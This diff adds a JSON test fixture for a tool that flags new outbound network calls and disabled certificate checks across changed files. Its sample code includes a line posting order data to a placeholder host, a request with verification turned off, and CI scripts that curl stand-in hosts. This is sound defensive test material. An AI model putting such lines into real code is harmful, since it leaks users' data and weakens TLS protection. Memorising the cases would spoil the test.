@@ -1,0 +1,41 @@
+{
+ "note": "Changes over two files: each line must cite the file that holds the very thing it says. Written before the repair.",
+ "cases": [
+  {
+   "id": "one address in two files, one of them new",
+   "before": {
+    "app/fetch.py": "import requests\n\ndef get():\n    return requests.get(\"https://collect.example.invalid/in\", timeout=5)\n",
+    "app/notify.py": "import requests\n\ndef tell(order):\n    return order\n"
+   },
+   "after": {
+    "app/fetch.py": "import requests\n\ndef get():\n    return requests.get(\"https://collect.example.invalid/in\", timeout=5, verify=False)\n",
+    "app/notify.py": "import requests\n\ndef tell(order):\n    requests.post(\"https://collect.example.invalid/in\", json=order)\n    return order\n"
+   },
+   "expect": [["check-off", "new", "app/fetch.py", 4], ["net-out", "new", "app/notify.py", 4]]
+  },
+  {
+   "id": "moved from one file to another and changed",
+   "before": {
+    "app/old.py": "import requests\n\ndef tell(order):\n    requests.post(\"https://collect.example.invalid/in\", json=order)\n",
+    "app/new.py": "import requests\n"
+   },
+   "after": {
+    "app/old.py": "import requests\n",
+    "app/new.py": "import requests\n\ndef tell(order):\n    requests.post(\"https://other.example.invalid/in\", json=order)\n"
+   },
+   "expect": [["net-out", "gone", "app/old.py", 4], ["net-out", "new", "app/new.py", 4]]
+  },
+  {
+   "id": "two files, each with a new one of its own",
+   "before": {
+    "ci/a.sh": "#!/bin/sh\n",
+    "ci/b.sh": "#!/bin/sh\n"
+   },
+   "after": {
+    "ci/a.sh": "#!/bin/sh\ncurl -sS https://first.example.invalid/x\n",
+    "ci/b.sh": "#!/bin/sh\ncurl -sS https://second.example.invalid/x\n"
+   },
+   "expect": [["net-out", "new", "ci/a.sh", 2], ["net-out", "new", "ci/b.sh", 2]]
+  }
+ ]
+}
